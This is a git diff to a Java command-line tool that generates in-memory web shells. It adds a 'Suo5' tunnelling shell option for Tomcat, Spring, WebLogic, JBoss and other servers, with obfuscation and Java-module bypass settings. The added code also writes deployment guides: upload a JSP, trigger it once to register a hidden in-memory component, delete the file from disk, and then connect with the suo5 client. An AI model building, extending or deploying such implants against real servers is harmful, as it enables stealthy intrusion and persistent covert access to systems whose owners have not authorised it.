@@ -80,6 +80,9 @@ public class Main {
         if (req.pskHex == null || !req.pskHex.matches("^[0-9a-fA-F]{64}$")) {
             throw new IllegalArgumentException("invalid psk_hex: must be 64 hex chars");
         }
+        if ("suo5".equals(normalizeShellTool(req.shellTool))) {
+            return generateSuo5(req);
+        }
         validateCapabilityCombination(req);
         if (req.trafficProfile != null && (req.trafficProfile.hash == null || req.trafficProfile.hash.trim().isEmpty())) {
             throw new IllegalArgumentException("traffic_profile.hash is required");
@@ -327,13 +330,16 @@ public class Main {
             }
             Map<String, List<String>> tools = catalog.get(serverName);
             List<String> shellTypes = tools == null ? Collections.<String>emptyList() : tools.get("NoOne");
+            List<String> suo5ShellTypes = tools == null ? Collections.<String>emptyList() : tools.get("Suo5");
             if (shellTypes == null || shellTypes.isEmpty()) {
                 continue;
             }
-            response.servers.add(new ServerCatalogEntry(
+            ServerCatalogEntry entry = new ServerCatalogEntry(
                     serverName,
                     server.getMinimumTargetJreVersion(),
-                    shellTypes));
+                    shellTypes);
+            if (suo5ShellTypes != null) entry.suo5ShellTypes.addAll(suo5ShellTypes);
+            response.servers.add(entry);
         }
         return response;
     }
@@ -473,6 +479,9 @@ public class Main {
         @com.google.gson.annotations.SerializedName("shell_types")
         public List<String> shellTypes = new ArrayList<>();
 
+        @com.google.gson.annotations.SerializedName("suo5_shell_types")
+        public List<String> suo5ShellTypes = new ArrayList<>();
+
         ServerCatalogEntry(String name, int minimumTargetJreVersion, List<String> shellTypes) {
             this.name = name;
             this.minimumTargetJreVersion = minimumTargetJreVersion;
@@ -480,6 +489,174 @@ public class Main {
                 this.shellTypes.addAll(shellTypes);
             }
         }
+    }
+
+    private static String normalizeShellTool(String value) {
+        String tool = valueOrEmpty(value).trim();
+        if (tool.isEmpty() || "noone".equalsIgnoreCase(tool)) return "noone";
+        if ("suo5".equalsIgnoreCase(tool)) return "suo5";
+        throw new IllegalArgumentException("unsupported shell_tool: " + value);
+    }
+
+    private static void validateSuo5Options(CliRequest req) {
+        if (!("tomcat".equals(canonicalContainer(req.container)) || "spring_mvc".equals(canonicalContainer(req.container))
+                || "spring_webflux".equals(canonicalContainer(req.container)) || "jetty".equals(canonicalContainer(req.container))
+                || "jetty5".equals(canonicalContainer(req.container)) || "undertow".equals(canonicalContainer(req.container))
+                || "jboss".equals(canonicalContainer(req.container)) || "resin".equals(canonicalContainer(req.container))
+                || "resin2".equals(canonicalContainer(req.container)) || "weblogic".equals(canonicalContainer(req.container))
+                || "websphere".equals(canonicalContainer(req.container)) || "glassfish".equals(canonicalContainer(req.container))
+                || "tongweb".equals(canonicalContainer(req.container)) || "bes".equals(canonicalContainer(req.container))
+                || "inforsuite".equals(canonicalContainer(req.container)) || "apusic".equals(canonicalContainer(req.container))
+                || "xxljob".equals(canonicalContainer(req.container)))) {
+            throw new IllegalArgumentException("unsupported_combination container=" + canonicalContainer(req.container));
+        }
+        String packer = normalizePacker(req.packer);
+        if (!packer.matches("^[A-Za-z0-9]+$")) {
+            throw new IllegalArgumentException("unsupported_combination packer=" + valueOrEmpty(req.packer));
+        }
+        if (req.targetJdk != 0 && req.targetJdk != 6 && req.targetJdk != 8
+                && req.targetJdk != 11 && req.targetJdk != 17 && req.targetJdk != 21) {
+            throw new IllegalArgumentException("unsupported_combination target_jdk=" + req.targetJdk);
+        }
+        String headerName = valueOrEmpty(req.suo5HeaderName).trim();
+        if (!headerName.isEmpty()) {
+            if (headerName.length() > 128) throw new IllegalArgumentException("invalid suo5_header_name: too long");
+            if (!headerName.matches("^[!#$%&'*+.^_`|~0-9A-Za-z-]+$")) {
+                throw new IllegalArgumentException("invalid suo5_header_name: must be an HTTP header token");
+            }
+        }
+        String headerValue = valueOrEmpty(req.suo5HeaderValue);
+        if (headerValue.indexOf('\r') >= 0 || headerValue.indexOf('\n') >= 0) {
+            throw new IllegalArgumentException("invalid suo5_header_value: must not contain CR/LF");
+        }
+        if (headerValue.length() > 512) {
+            throw new IllegalArgumentException("invalid suo5_header_value: exceeds 512 chars");
+        }
+    }
+
+    static CliResponse generateSuo5(CliRequest req) throws Exception {
+        validateSuo5Options(req);
+        validateGenerationOptions(req);
+        String packer = normalizePacker(req.packer);
+        Packer packerImplementation = "class".equals(packer)
+                ? null
+                : PackerRegistry.getInstance().get(packer);
+        byte[] connectorBytes = loadConnectorBytes();
+        String connectorSha = sha256Hex(connectorBytes);
+        String expectedConnectorSha = loadConnectorSha256();
+        if (expectedConnectorSha == null || expectedConnectorSha.isEmpty()) {
+            throw new IllegalStateException("missing embedded connector.sha256 resource");
+        }
+        if (!expectedConnectorSha.equalsIgnoreCase(connectorSha)) {
+            throw new IllegalStateException("embedded NoOneConnector.class sha256 mismatch");
+        }
+        String server = mapServer(req.container);
+        String componentType = mapComponentType(req.container, req.component);
+        boolean jakarta = componentType.startsWith(ShellType.JAKARTA);
+        int targetJdk = req.targetJdk <= 0 ? (jakarta ? 17 : 8) : req.targetJdk;
+        int targetJreVersion = 44 + targetJdk;
+        String urlPattern = normalizeUrlPattern(req.component, req.urlPattern);
+        String customShellClassName = null;
+        if (req.className != null && !req.className.trim().isEmpty()) {
+            String trimmedClass = req.className.trim();
+            if (!trimmedClass.matches("^[A-Za-z_$][A-Za-z0-9_$]*(\\.[A-Za-z_$][A-Za-z0-9_$]*)*$")) {
+                throw new IllegalArgumentException("invalid class_name: must be a valid Java FQCN");
+            }
+            customShellClassName = trimmedClass;
+        }
+        String injectorClassName = null;
+        if (packerImplementation != null && packerImplementation.requiresSpringExpressionPackage()) {
+            injectorClassName = packerImplementation.generateSpringExpressionClassName();
+        }
+        String injectorHelperClassName = valueOrEmpty(req.injectorHelperClassName).trim();
+        if (injectorHelperClassName.isEmpty()) injectorHelperClassName = null;
+        boolean shrink = req.shrink == null || req.shrink.booleanValue();
+        boolean debug = req.debug != null && req.debug.booleanValue();
+        boolean bypassJavaModule = req.byPassJavaModule != null && req.byPassJavaModule.booleanValue();
+        boolean lambdaSuffix = req.lambdaSuffix != null && req.lambdaSuffix.booleanValue();
+        ShellConfig.ShellConfigBuilder shellBuilder = ShellConfig.builder()
+                .server(server)
+                .serverVersion(valueOrEmpty(req.serverVersion).trim())
+                .shellTool("Suo5")
+                .shellType(componentType)
+                .targetJreVersion(targetJreVersion)
+                .shrink(shrink)
+                .debug(debug)
+                .byPassJavaModule(bypassJavaModule)
+                .lambdaSuffix(lambdaSuffix);
+        if (req.obfuscation != null && req.obfuscation.enabled
+                && (packerImplementation == null || !packerImplementation.transportedAsSpelExpression())) {
+            Map<String, Object> obfuscationOptions = new java.util.LinkedHashMap<>();
+            shellBuilder.obfuscation(ObfuscationConfig.enabled(obfuscationOptions));
+            shellBuilder.obfuscationScope(ObfuscationScope.valueOf(valueOrDefault(req.obfuscationScope, "ALL").toUpperCase(Locale.ROOT)));
+        }
+        ShellConfig config = shellBuilder.build();
+        InjectorConfig.InjectorConfigBuilder injectorBuilder = InjectorConfig.builder()
+                .urlPattern(urlPattern)
+                .staticInitialize(req.staticInitialize != null && req.staticInitialize.booleanValue());
+        if (customShellClassName != null) injectorBuilder.shellClassName(customShellClassName);
+        if (injectorClassName != null) injectorBuilder.injectorClassName(injectorClassName);
+        if (injectorHelperClassName != null) injectorBuilder.injectorHelperClassName(injectorHelperClassName);
+        InjectorConfig injectorConfig = injectorBuilder.build();
+        com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config.Suo5ConfigBuilder<?, ?> suo5Builder =
+                com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config.builder();
+        String headerName = valueOrEmpty(req.suo5HeaderName).trim();
+        String headerValue = valueOrEmpty(req.suo5HeaderValue);
+        if (!headerName.isEmpty()) suo5Builder.headerName(headerName);
+        if (!headerValue.isEmpty()) suo5Builder.headerValue(headerValue);
+        if (customShellClassName != null) suo5Builder.shellClassName(customShellClassName);
+        com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config suo5Config = suo5Builder.build();
+        System.setProperty("memshell.plugins.dir", "/nonexistent-noone-disabled");
+        MemShellResult result = new MemShellGenerator().generate(config, injectorConfig, suo5Config);
+        String actualHeaderName = headerName.isEmpty() ? "User-Agent" : headerName;
+        String actualHeaderValue = headerValue.isEmpty() ? "" : headerValue;
+        if (result.getShellToolConfig() instanceof com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config) {
+            com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config generated =
+                    (com.reajason.javaweb.memshell.shelltool.suo5.Suo5Config) result.getShellToolConfig();
+            if (generated.getHeaderName() != null && !generated.getHeaderName().isEmpty()) actualHeaderName = generated.getHeaderName();
+            if (generated.getHeaderValue() != null) actualHeaderValue = generated.getHeaderValue();
+        }
+        CliResponse resp = new CliResponse();
+        resp.connectorSha256 = connectorSha;
+        resp.artifacts.add(buildArtifact(result, packer));
+        resp.deployGuide = buildSuo5DeployGuide(req, componentType, targetJdk, packer, urlPattern, actualHeaderName, actualHeaderValue, result);
+        resp.rollbackGuide = buildRollbackGuide(req, componentType, packer, result);
+        return resp;
+    }
+
+    private static String buildSuo5DeployGuide(CliRequest req, String componentType, int targetJdk, String packer,
+                                               String urlPattern, String headerName, String headerValue, MemShellResult result) {
+        StringBuilder sb = new StringBuilder();
+        sb.append("Target: ").append(req.container).append(" / ").append(componentType)
+                .append(" (JDK ").append(targetJdk).append(")\n");
+        sb.append("Shell Tool: Suo5 (Suo5 2.x client)\n");
+        sb.append("Packer: ").append(packer).append("\n");
+        sb.append("Shell Class: ").append(result.getShellClassName()).append("\n");
+        sb.append("Injector Class: ").append(result.getInjectorClassName()).append("\n");
+        String component = canonicalComponent(req.component);
+        if ("filter".equals(component) || "jakarta_filter".equals(component)
+                || "servlet".equals(component) || "jakarta_servlet".equals(component)
+                || "spring_controller".equals(component) || "spring_jakarta_controller".equals(component)
+                || "spring_webflux_handler_method".equals(component)
+                || "spring_webflux_handler_function".equals(component)
+                || "raw_websocket".equals(component) || "jakarta_raw_websocket".equals(component)) {
+            sb.append("URL Pattern: ").append(urlPattern).append("\n");
+        }
+        sb.append("Traffic Gate: HTTP Header ").append(headerName).append(": ").append(headerValue).append("\n");
+        if ("User-Agent".equalsIgnoreCase(headerName)) {
+            sb.append("Client: ./suo5 -t http://<target-url> --ua \"").append(headerValue).append("\"\n");
+        } else {
+            sb.append("Client: ./suo5 -t http://<target-url> -H \"").append(headerName).append(": ").append(headerValue).append("\"\n");
+        }
+        if ("jsp".equals(packer) || "JSP".equals(packer) || packer.contains("JSP")) {
+            sb.append("Deploy: Upload the generated ").append(packer.contains("JSPX") ? ".jspx" : ".jsp")
+                    .append(" into the web root and request it once via HTTP GET to register the in-memory Suo5 component, then remove the file from disk.");
+        } else if ("class".equals(packer)) {
+            sb.append("Deploy: Load the generated Injector .class bytes into the target JVM and instantiate its no-arg constructor.");
+        } else {
+            sb.append("Deploy: ").append(deployInstruction(packer));
+        }
+        return sb.toString();
     }
 
     public static MemShellResult generateConnector(ShellConfig config, InjectorConfig injectorConfig,
